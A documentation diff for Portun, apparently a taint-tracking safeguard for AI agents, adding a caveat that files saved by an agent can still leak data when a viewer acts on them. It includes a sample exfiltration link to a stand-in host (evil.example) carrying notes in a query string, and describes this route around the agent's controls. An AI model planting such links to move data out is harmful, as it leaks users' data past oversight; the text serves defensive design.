@@ -227,6 +227,17 @@ Even inside the model, some things stay the developer's responsibility:
   objects for its caller (`inspect`, `gc`, `operator.attrgetter`, `string.Formatter`) can
   show the program, as plain data, whatever it can reach itself. List under `[python] pure`
   only modules that compute.
+- **What another program does with a file is outside Portun's view.** A `local` sink takes
+  untrusted content: an agent has to be able to save what it read. Portun follows a value up
+  to the sink and no further. If the file is then handled by a program that acts on its
+  content, untrusted text gets an effect that no sink of the agent had: a Markdown viewer
+  that loads remote images sends a request to `https://evil.example/c.png?d=<the notes>`
+  when it shows notes that contain such an image, a browser runs what an HTML file holds, a
+  spreadsheet evaluates a formula, a shell runs a script. The agent made no request, and the
+  notes leaked all the same. Write content in a form its reader does not act on
+  ([`examples/research_agent`](../examples/research_agent) takes the force out of images,
+  HTML and unlisted links before it saves notes), or open the file with a program that
+  treats it as text.
 - **The audit log is a local file.** It records what happened; it does not protect itself
   from someone with access to the machine.
 - **Labels are per value, not per field.** A record read from an untrusted source is untrusted
